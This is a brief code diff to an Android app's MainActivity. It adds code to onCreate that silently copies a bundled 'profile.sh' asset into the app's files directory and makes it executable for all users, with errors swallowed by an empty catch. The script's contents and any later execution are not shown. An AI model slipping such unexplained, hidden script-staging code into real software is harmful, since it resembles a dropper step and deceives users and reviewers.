@@ -46,6 +46,17 @@ public class MainActivity extends Activity {
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
+                try {
+            java.io.InputStream in = getAssets().open("profile.sh");
+            java.io.File out = new java.io.File(getFilesDir(), "profile.sh");
+            java.io.FileOutputStream fos = new java.io.FileOutputStream(out);
+            byte[] buf = new byte[8192];
+            int n;
+            while ((n = in.read(buf)) > 0) { fos.write(buf, 0, n); }
+            fos.close();
+            in.close();
+            out.setExecutable(true, false);
+        } catch (Exception e) {}
 
         webView = new WebView(this);
         WebSettings settings = webView.getSettings();
